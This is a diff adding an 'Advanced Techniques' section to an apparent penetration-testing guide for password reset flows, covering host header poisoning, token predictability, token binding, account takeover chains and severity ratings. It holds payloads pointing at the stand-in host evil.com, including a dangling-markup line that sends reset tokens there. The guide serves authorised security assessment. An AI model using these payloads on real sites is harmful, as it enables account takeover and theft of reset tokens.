@@ -110,7 +110,80 @@ Flag any test skipped because it could reset a credential, send mail, or touch a
 - Note the exact request count and any check skipped for safety.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced Techniques
+
+### Host header poisoning payloads
+
+Send each payload one at a time on the password reset request; check the delivered link for host change:
+
+| Payload | Header | Purpose |
+|---|---|---|
+| `Host: evil.com` | Host | Direct host override |
+| `Host: legitimate.com\r\nHost: evil.com` | Host (duplicated) | First/last wins ambiguity |
+| `Host: legitimate.com@evil.com` | Host | Userinfo prefix bypass |
+| `Host: legitimate.com:evil.com` | Host | Port-field abuse |
+| `X-Forwarded-Host: evil.com` | X-Forwarded-Host | Proxy trust chain |
+| `X-Host: evil.com` | X-Host | Alternative proxy header |
+| `X-Forwarded-Server: evil.com` | X-Forwarded-Server | Server-name override |
+| `X-Original-URL: https://evil.com/reset` | X-Original-URL | URL rewrite override |
+| `Forwarded: host=evil.com` | Forwarded (RFC 7239) | Standard forwarded header |
+| `Host: evil.com:443` | Host with port | Port appended to bypass strict match |
+
+### Dangling markup token exfiltration
+
+If the reset email contains HTML and the host injection lands inside an `<a href="...">` tag, inject a dangling markup payload to exfiltrate the token to an attacker-controlled server:
+
+```
+Host: legitimate.com:<a href="https://evil.com/?
+```
+
+The email HTML parser may close the tag at the next `"` in the email body, capturing the reset token in the query string sent to `evil.com`.
+
+### Reset token predictability checks
+
+| Check | Method | Weakness indicator |
+|---|---|---|
+| Timestamp-based | Request two tokens within 1 second, compare | Tokens share prefix or differ by small increment |
+| Sequential | Request 3 tokens, check for incrementing pattern | Predictable next-token value |
+| Weak PRNG | Collect 5+ tokens, check entropy distribution | Low entropy, repeating patterns, short tokens (<20 chars) |
+| MD5/SHA1 of email | Hash the email address, compare to token | Token matches hash of known input |
+| UUID v1 | Check if token matches UUID v1 format | Contains timestamp and MAC address |
+| Base64 decode | Decode the token | Contains plaintext email, user ID, or timestamp |
+
+### Token scope and binding issues
+
+1. **Cross-account token replay**: Request reset for Account A, use the token URL but change the email/user parameter to Account B.
+2. **Token not invalidated after use**: Use a valid token, then use it again — second use should fail.
+3. **Token not invalidated after password change**: Change password via settings, then try the previously issued reset token.
+4. **Token survives new request**: Request reset, then request again — first token should be invalidated.
+5. **API reset without email verification**: Check if `POST /api/reset-password` accepts `{token, new_password}` without verifying the token was delivered to the account owner's email.
+6. **Password reset via user ID**: Replace email parameter with numeric user ID: `{"user_id": 12345, "password": "new"}`.
+
+### Chaining for account takeover
+
+| Chain | Steps | Impact |
+|---|---|---|
+| Host poison → token capture → ATO | Poison host → victim clicks → token sent to attacker → reset password | Full account takeover |
+| CSRF + reset | Force victim to submit reset form → token sent to victim email → combine with email access | ATO if email compromised |
+| Open redirect + reset | Reset link with open redirect parameter → redirect token to attacker | Token exfiltration |
+| Response manipulation | Intercept "invalid token" → change to 200 OK in client-side validation | Bypass token validation (client-side only) |
+
+### Severity assessment
+
+| Finding | Severity | Condition |
+|---|---|---|
+| Host header controls reset link host | Critical | Token routed to attacker-controlled domain |
+| Reset token not bound to account | Critical | Token from Account A resets Account B |
+| Predictable/sequential tokens | High | Feasible brute-force within token lifetime |
+| Token reuse after consumption | High | Enables replay within window |
+| No token expiry | Medium | Token valid indefinitely |
+| Dangling markup exfiltration | High | HTML email with injectable host |
+| Token survives password change | Medium | Stale tokens remain valid |
+| Verbose error on invalid token | Low | Reveals token format or expiry info |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research — Password Reset Poisoning: https://portswigger.net/research/password-reset-poisoning
+- HackTricks — Reset Password: https://book.hacktricks.wiki/en/pentesting-web/reset-password.html
